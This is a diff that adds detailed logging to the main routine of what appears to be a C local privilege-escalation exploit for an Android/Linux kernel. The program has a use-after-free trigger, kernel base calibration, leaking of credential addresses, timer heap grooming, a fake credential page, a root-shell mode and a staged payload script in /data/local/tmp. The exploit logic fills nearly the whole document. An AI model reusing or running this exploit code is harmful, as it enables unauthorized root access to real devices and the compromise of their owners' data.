+    }
 
     /* rootd 客户端：timer rootd '<cmd>'，不需要 conf，也不需要 root */
     if (argc > 1 && !strcmp(argv[1], "rootd"))
@@ -3357,20 +3700,21 @@ int main(int argc, char **argv)
             n += l;
         }
         cmd[n] = 0;
+        logf("[run] entry=rootd-client pid=%d command=%s\n", getpid(), cmd);
         return rootd_client(cmd);
     }
 
-    /* victim re-exec with empty argv[0] (UAF trigger) */
+    /* Victim re-exec exits immediately; keep diagnostics out of this race path. */
     if (argv[0] && argv[0][0] == '\0')
         _exit(42);
+
+    log_runtime_context(argc, argv);
 
     if (argi < argc && !strcmp(argv[argi], "--conf"))
     {
         if (argi + 1 >= argc)
         {
-            fprintf(stderr,
-                    "usage: %s --conf <conf> [ids|leak|shell|fake] [cpu N]\n",
-                    argv[0] ? argv[0] : "timer");
+            logf("[-] argument error: --conf requires a file path\n");
             return 1;
         }
         conf_path = argv[argi + 1];
@@ -3391,66 +3735,117 @@ int main(int argc, char **argv)
             g_fake_stage = 1;
         else if (!strcmp(mode, "cpu") && argi < argc)
             g_cpu = atoi(argv[argi]);
+        else
+            logf("[run] unrecognized mode=%s; default mode selected\n", mode);
     }
+    logf("[run] selected mode=%s shell=%d leak_only=%d ids_only=%d fake=%d "
+         "cpu=%d conf=%s\n", mode ? mode : "default", shell_mode, leak_only,
+         ids_only, g_fake_stage, g_cpu, conf_path ? conf_path : "<missing>");
 
     if (!conf_path)
     {
-        fprintf(stderr,
-                "usage: %s --conf <conf> [ids|leak|shell|fake] [cpu N]\n",
-                argv[0] ? argv[0] : "timer");
+        logf("[-] argument error: conf path missing; expected --conf <conf> "
+             "[ids|leak|shell|fake] [cpu N]\n");
         return 1;
     }
     if (load_conf(conf_path))
+    {
+        logf("[run] end result=configuration_error exit_code=1\n");
         return 1;
+    }
 
     raw = malloc(48u << 20);
     if (!raw)
     {
-        logf("[-] cannot allocate the 48 MiB trace buffer\n");
+        logf("[-] malloc failed bytes=%u errno=%d (%s)\n", 48u << 20, errno,
+             strerror(errno));
         return 1;
     }
+    logf("[memory] allocated trace_buffer=%p bytes=%u\n", (void *)raw,
+         48u << 20);
 
     {
         struct rlimit rl;
 
         if (!getrlimit(RLIMIT_NOFILE, &rl))
         {
+            struct rlimit before = rl;
+
             rl.rlim_cur = rl.rlim_max;
             if (rl.rlim_cur > 65536)
                 rl.rlim_cur = 65536;
-            (void)setrlimit(RLIMIT_NOFILE, &rl);
+            int rc = setrlimit(RLIMIT_NOFILE, &rl);
+            int e = rc < 0 ? errno : 0;
+            struct rlimit after;
+
+            if (getrlimit(RLIMIT_NOFILE, &after) == 0)
+                logf("[resource] RLIMIT_NOFILE before=%llu/%llu requested=%llu/%llu "
+                     "after=%llu/%llu set_rc=%d errno=%d\n",
+                     (unsigned long long)before.rlim_cur,
+                     (unsigned long long)before.rlim_max,
+                     (unsigned long long)rl.rlim_cur,
+                     (unsigned long long)rl.rlim_max,
+                     (unsigned long long)after.rlim_cur,
+                     (unsigned long long)after.rlim_max, rc, e);
+            else
+                logf("[resource] RLIMIT_NOFILE readback failed errno=%d (%s)\n",
+                     errno, strerror(errno));
         }
+        else
+            logf("[resource] getrlimit(RLIMIT_NOFILE) failed errno=%d (%s)\n",
+                 errno, strerror(errno));
     }
 
-    pin(g_cpu);
-    logf("[+] pid=%d cpu=%d\n", getpid(), g_cpu);
+    errno = 0;
+    int pin_rc = pin(g_cpu);
+    int pin_errno = pin_rc < 0 ? errno : 0;
+    logf("[scheduler] setaffinity cpu=%d rc=%d errno=%d%s%s%s\n", g_cpu,
+         pin_rc, pin_errno, pin_errno ? " (" : "",
+         pin_errno ? strerror(pin_errno) : "", pin_errno ? ")" : "");
+    logf("[phase] trace_setup begin\n");
     bump_trace_buffer();
     enable_events();
     kick_rss();
     usleep(50000);
+    logf("[phase] trace_setup end\n");
 
+    logf("[phase] page_type_discovery begin\n");
     if (discover_page_types(raw) != 0)
+    {
+        logf("[run] end result=page_type_discovery_failed exit_code=1\n");
         return 1;
+    }
     if (ids_only)
+    {
+        logf("[run] end result=ids_only_complete exit_code=0\n");
         return 0;
+    }
 
+    logf("[phase] base_calibration begin\n");
     g_base = calibrate_base(raw);
     if (!g_base)
     {
-        logf("[-] base calibration failed\n");
+        logf("[-] base calibration failed result=no_candidate\n");
+        logf("[run] end result=base_calibration_failed exit_code=1\n");
         return 1;
     }
+    logf("[phase] base_calibration end result=ok base=%#llx\n", g_base);
+    logf("[phase] timer_prefill begin requested=%d\n", PREFILL_TIMERS);
     prefill_timers(PREFILL_TIMERS);
 
     pid_t C = -1;
     int go_fd = -1, st_fd = -1;
+    logf("[phase] cred_leak begin\n");
     unsigned long long R = leak_cred(raw, &C, &go_fd, &st_fd, shell_mode,
                                      &g_child_task);
     if (!R)
     {
-        logf("[-] cred leak failed\n");
+        logf("[-] cred leak failed result=no_credential_address\n");
+        logf("[run] end result=cred_leak_failed exit_code=1\n");
         return 1;
     }
+    logf("[phase] cred_leak end result=ok child=%d task=%#llx cred=%#llx\n",
+         C, g_child_task, R);
     logf("[+] child=%d cred=%#llx target=%#llx (uid_off=%#llx)\n", C, R,
          R + g_cfg.cred_uid_off, g_cfg.cred_uid_off);
     if (leak_only)
@@ -3465,6 +3860,8 @@ int main(int argc, char **argv)
     /* KEEP_STAGE：不要覆盖 /data/local/tmp/ksu_stage.sh（外面已经放好自定义负载） */
     if (g_fake_stage && !getenv("KEEP_STAGE"))
         write_ksu_script();
+    else if (g_fake_stage)
+        logf("[ksu-script] generation=skipped reason=KEEP_STAGE\n");
     ensure_pool();
     ensure_raw();
     /*
@@ -3477,8 +3874,15 @@ int main(int argc, char **argv)
         unsigned char tmp[65536];
 
         for (int c = 0; c < 8; c++)
-            while (read(g_rawfd[c], tmp, sizeof(tmp)) > 0)
-                ;
+        {
+            size_t drained = 0;
+            ssize_t n;
+
+            while ((n = read(g_rawfd[c], tmp, sizeof(tmp))) > 0)
+                drained += (size_t)n;
+            logf("[trace] initial_drain cpu=%d bytes=%zu end_errno=%d\n", c,
+                 drained, n < 0 ? errno : 0);
+        }
     }
 
     if (!g_fake_stage)
@@ -3892,38 +4296,25 @@ int main(int argc, char **argv)
             close(fd);
             if (n > 0)
             {
-                char *q;
-
                 buf[n] = 0;
-                q = strstr(buf, "Uid:");
-                if (q)
+                logf("[probe] proc_status_begin pid=%d bytes=%d\n", C, n);
+                for (char *q = buf; *q;)
                 {
                     char *e = strchr(q, '\n');
 
                     if (e)
                         *e = 0;
-                    logf("[probe] %s\n", q);
+                    logf("[probe] status %s\n", q);
+                    if (!e)
+                        break;
+                    q = e + 1;
                 }
-                q = strstr(buf, "Name:");
-                if (q)
-                {
-                    char *e = strchr(q, '\n');
-
-                    if (e)
-                        *e = 0;
-                    logf("[probe] %s\n", q);
-                }
-                q = strstr(buf, "CapEff:");
-                if (q)
-                {
-                    char *e = strchr(q, '\n');
-
-                    if (e)
-                        *e = 0;
-                    logf("[probe] %s\n", q);
-                }
+                logf("[probe] proc_status_end pid=%d\n", C);
             }
         }
+        else
+            logf("[probe] open %s failed errno=%d (%s)\n", path, errno,
+                 strerror(errno));
     }
     }
     {
@@ -3935,15 +4326,25 @@ int main(int argc, char **argv)
 
             if (gf >= 0)
             {
-                write(gf, "1", 1);
-                close(gf);
-                logf("[+] gate opened: %s\n", gate);
+                ssize_t nw = write(gf, "1", 1);
+                int we = nw < 0 ? errno : 0;
+                int cr = close(gf);
+                int ce = cr < 0 ? errno : 0;
+
+                logf("[gate] path=%s write_bytes=%zd write_errno=%d "
+                     "close_rc=%d close_errno=%d\n", gate, nw, we, cr, ce);
             }
             else
-                logf("[!] gate open failed errno=%d\n", errno);
+                logf("[gate] open path=%s failed errno=%d (%s)\n", gate,
+                     errno, strerror(errno));
         }
-        else if (write(go_fd, "A", 1) != 1)
-            logf("[!] child wake write failed\n");
+        else
+        {
+            ssize_t nw = write(go_fd, "A", 1);
+
+            logf("[child] wake_pipe fd=%d write_bytes=%zd errno=%d\n", go_fd,
+                 nw, nw < 0 ? errno : 0);
+        }
     }
     close(go_fd);
 
@@ -3951,9 +4352,17 @@ int main(int argc, char **argv)
         struct child_report rep;
         struct pollfd pf = {.fd = st_fd, .events = POLLIN};
         ssize_t rn = -1;
+        int pr;
+        int poll_errno;
 
-        if (poll(&pf, 1, 10000) > 0)
+        errno = 0;
+        pr = poll(&pf, 1, 10000);
+        poll_errno = pr < 0 ? errno : 0;
+        if (pr > 0)
             rn = read(st_fd, &rep, sizeof(rep));
+        logf("[child] report_poll fd=%d timeout_ms=10000 poll_rc=%d "
+             "revents=%#x poll_errno=%d read_bytes=%zd\n", st_fd, pr,
+             pf.revents, poll_errno, rn);
         close(st_fd);
         if (rn == (ssize_t)sizeof(rep) && rep.magic == CHILD_MAGIC)
         {
@@ -3995,6 +4404,7 @@ int main(int argc, char **argv)
         park_forever("fake cred page held; reboot to clean");
     if (g_held)
         park_forever("root shell finished; failed-plant zombies are held");
+    logf("[run] end result=completed exit_code=0\n");
     logf("[+] done\n");
     return 0;
 }
